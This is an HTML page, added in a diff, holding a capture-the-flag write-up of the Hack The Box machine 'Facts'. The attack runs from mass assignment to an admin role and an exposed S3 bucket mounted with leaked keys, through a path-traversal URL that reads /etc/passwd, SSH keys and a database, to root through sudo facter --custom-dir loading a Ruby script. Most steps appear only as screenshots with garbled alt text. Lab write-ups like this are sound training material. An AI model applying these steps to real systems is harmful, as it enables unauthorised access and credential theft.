@@ -1,0 +1,177 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Facts - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Facts, an easy Hack The Box machine: mass assignment to admin, an S3 bucket and an LFI, and a Facter fact-loading trick for privilege escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Facts</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-04-23">April 23, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>14 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Mass Assignment</span>
+                <span class="writeup-tag">AWS S3</span>
+                <span class="writeup-tag">LFI</span>
+                <span class="writeup-tag">Facter</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/facts/facts.png" alt="Facts" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/01.png" alt=") nmap -p- --open --min-rate 5000 -sS -n -Pn 10.129.244.96 -0G allports -vvv" width="981" height="573" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/02.png" alt="http://10.129.244.96 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.2" width="1919" height="158" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/03.png" alt="I:Etp:/;;acts.htb/ 200 0K Cookies_factsapp_session, CountryRESERVEDZZ, Emailconta" width="1893" height="110" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/04.png" alt=" 10.26.1.139 10.10.15.253 Facts - 10.129.244.96" width="1770" height="990" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/05.png" alt="Connected to 10.129.244.96 (10.129.244.96) port 54321" width="1437" height="747" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/06.png" alt=") gobuster dir -u http://facts.htb/ -w /usr/share/seclists/Discovery/Web-Content/directory" width="1353" height="461" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/07.png" alt="/admin ($tatus:7302) S'Lze: p -Vhttp://facts.htb/admtn/'logtn ." width="872" height="49" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/08.png" alt="Z€: /3" width="521" height="20" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/09.png" alt="Copyright © 2015 - 2026 ZXTIITIATS Dseeintro. Version 29.0" width="1838" height="128" loading="lazy" decoding="async"></figure>
+          <p>The login response is interesting.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/10.png" alt="interactions. However, if backend validation is weak, AJAX endpoints can" width="1119" height="680" loading="lazy" decoding="async"></figure>
+          <p>It tells us there is mass assignment: the API accepts fields we shouldn't be able to set.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/11.png" alt="Client v" width="414" height="201" loading="lazy" decoding="async"></figure>
+          <p>So we change the password.</p>
+          <p>And add the role.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/12.png" alt="Captura 12." width="206" height="35" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/13.png" alt="Admin. Panel » Profile »" width="1918" height="939" loading="lazy" decoding="async"></figure>
+          <p>Admin access, done.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/14.png" alt="&lt;redacted&gt;" width="415" height="535" loading="lazy" decoding="async"></figure>
+          <p>Curious.</p>
+          <p>Let's save this, because remember something was exposed on 54321.</p>
+          <p>Let's see if we can reach that port from our machine - and whether it really is AWS.</p>
+          <p>We run aws configure (for more information, check 167. Sink).</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/15.png" alt="ErrorCodeBadRequest/CodeMessageAn unsupported API call for method: POST at &amp;#39;/&amp;" width="1835" height="184" loading="lazy" decoding="async"></figure>
+          <p>It does look like AWS.</p>
+          <p>Since this mentions an AWS S3 filesystem, let's research it online.</p>
+          <p>Apparently we can mount it on our system.</p>
+          <p>We'll need s3fs.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/16.png" alt="ok X13s  » apt install s3fs;" width="380" height="85" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/17.png" alt=" echo 'AKIAB1F9EA1F@083338D:7hKY838ZKOhYcvuTOpFz96XEbFKzf1AOpbASiaZD'  .passwd-s3fs" width="1020" height="305" loading="lazy" decoding="async"></figure>
+          <p>We give the credentials file 600 permissions.</p>
+          <p>We create the mount point for the bucket.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/18.png" alt=") chmod 600 .passwd-s3fs" width="350" height="79" loading="lazy" decoding="async"></figure>
+          <p>And mount it.</p>
+          <pre data-language=""><code>s3fs randomfacts /mnt/s3_bucket -o passwd_file=/home/lordvortex/Academy/HTB/maquina/content/.passwd-s3fs -o host=http://10.129.48.205:54321 -o use_path_request_style -o nonempty -o dbglevel=info -f</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/19.png" alt="» s3fs randomfacts /mnt/s3 bucket -o passwd_file=/home/lordvortex/Academy/HTB/maquina/cont" width="1919" height="722" loading="lazy" decoding="async"></figure>
+          <p>Apparently this mounts everything under the web's /randomfacts path.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/20.png" alt="drwxr-xr-x root root 26 B Wed Apr" width="1194" height="702" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/21.png" alt="Search. Q Dashboard  Settings ' General Sit" width="1832" height="281" loading="lazy" decoding="async"></figure>
+          <p>Let's check whether we can write to the bucket.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/22.png" alt="@) =/mnt/s3_bucket  &amp;  v " width="598" height="184" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/23.png" alt="£ Admin. Panel » Settings - x  facts.htb/randomfacts/hola.i x  +" width="711" height="277" loading="lazy" decoding="async"></figure>
+          <p>This runs on nginx - let's see if it executes PHP.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/24.png" alt="© Admin. Panel » Settings - x  facts.htb/randomfacts/hola. x  +" width="1511" height="176" loading="lazy" decoding="async"></figure>
+          <p>It does not interpret it.</p>
+          <p>OK.</p>
+          <p>Searching online we run into this.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/25.png" alt="issue occurs in the download_private_file functionality when the application is configured" width="1067" height="452" loading="lazy" decoding="async"></figure>
+          <p>Mounting the S3 was not even necessary :/</p>
+          <p>This vulnerability is related to its predecessor CVE-2024-46987, except the one we exploit only works if the user has CamaleonCmsAwsUploader on the backend.</p>
+          <p>If we browse to</p>
+          <pre data-language=""><code>http://facts.htb/admin/media/download_private_file?file=../../../../../../etc/passwd</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/26.png" alt="6 games 60:games : /usr/games: /usx/sbin/nologin" width="863" height="911" loading="lazy" decoding="async"></figure>
+          <p>we have the LFI.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/27.png" alt="&lt;redacted&gt; &lt;redacted&gt;" width="1919" height="250" loading="lazy" decoding="async"></figure>
+          <p>We could try reading their SSH keys.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/28.png" alt="&lt;redacted&gt; &lt;redacted&gt;" width="1910" height="417" loading="lazy" decoding="async"></figure>
+          <p>We found the configuration file.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/29.png" alt="&lt;redacted&gt; . &lt;redacted&gt; irefox%2F145.0&amp;10.10.15.253' 'http://fa" width="1655" height="931" loading="lazy" decoding="async"></figure>
+          <p>The database configuration.</p>
+          <p>It uses SQLite.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/30.png" alt="&lt;redacted&gt; W5 ESOQHDUEBKk &lt;redacted&gt; Ueew2Zb2S TRVMRWR61Q38PCB" width="1919" height="234" loading="lazy" decoding="async"></figure>
+          <p>There was nothing there.</p>
+          <p>Let's download production.sqlite3.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/31.png" alt="SQLite version 3.40.1 2022-12-28" width="886" height="374" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/32.png" alt="1adminadminadmin@local.com  &lt;redacted&gt; jxX08aR . WmE7qyhwplONGGBLEKD 16t ." width="1915" height="258" loading="lazy" decoding="async"></figure>
+          <p>It is bcrypt.</p>
+          <p>Let's try building a custom wordlist.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/33.png" alt=") cat /usr/share/wordlists/rockyou.txt  grep -i 'camaleon’" width="706" height="60" loading="lazy" decoding="async"></figure>
+          <p>None of them worked.</p>
+          <p>Let's let hashcat run.</p>
+          <p>Nothing.</p>
+          <p>OK, one thing.</p>
+          <p>Remember that when looking for SSH keys, not every system uses id_rsa.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/34.png" alt="Gj &lt;redacted&gt; W5 fES0QHbUEBKk &lt;redacted&gt; jUeew2Zb2STRVMRWR61Q38PCBVAQ" width="1919" height="385" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/35.png" alt="The authenticity of host '10.129.48.205 (10.129.48.205)' can't be established." width="864" height="213" loading="lazy" decoding="async"></figure>
+          <p>It is encrypted.</p>
+          <p>Let's try to decrypt it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/36.png" alt="Cost 1 (KDF/cipher 0=MD5/AES 1=MD5/3DES 2=Bcrypt/AES) is 2 for all loaded hashes" width="1175" height="345" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/37.png" alt="Last login: Wed Jan 28 16:17:19 UTC 2026 from 10.10.14.4 on ssh" width="809" height="707" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/38.png" alt="env_reset, mail_badpass, secure_path=/usr/local/sbin)" width="606" height="247" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/39.png" alt="trivia@facts:/home/william$ /usr/bin/facter --help" width="1654" height="866" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/40.png" alt="trivia@facts:/home/william$ /usr/bin/facter -v" width="682" height="106" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/41.png" alt="Executable Functions" width="945" height="219" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/42.png" alt="This function is performed by the privileged user if executed via - because the acquired p" width="1186" height="590" loading="lazy" decoding="async"></figure>
+          <p>It says we should set the FACTERLIB environment variable to a directory, and then running facter will execute the first Ruby script in that directory.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/43.png" alt="trivia@facts:/tmp$ cat script.rb" width="405" height="158" loading="lazy" decoding="async"></figure>
+          <p>That will be our script.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/44.png" alt="sudo: sorry, you are not allowed to set the following environment variables: FACTERLIB" width="1052" height="125" loading="lazy" decoding="async"></figure>
+          <p>Since sudo won't let us set the environment variable, we need another way.</p>
+          <p>Facter has this command-line parameter to load "facts".</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/45.png" alt="facter options query query ..." width="887" height="285" loading="lazy" decoding="async"></figure>
+          <p>Let's pass our directory (where the script lives) and see if it runs.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/46.png" alt="trivia@facts:/tmp$ sudo /usr/bin/facter --custom-dir=/tmp/" width="707" height="151" loading="lazy" decoding="async"></figure>
+          <p>It does run.</p>
+          <p>Let's make bash SUID.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/47.png" alt="trivia@facts:/tmp$ cat script.rb" width="423" height="113" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/48.png" alt="-rwsr-xr-x 1 root root 1740896 Mar 5 2025 ENEEER" width="613" height="136" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/facts/49.png" alt="trivia@facts:/tmp$ bash -p" width="340" height="155" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
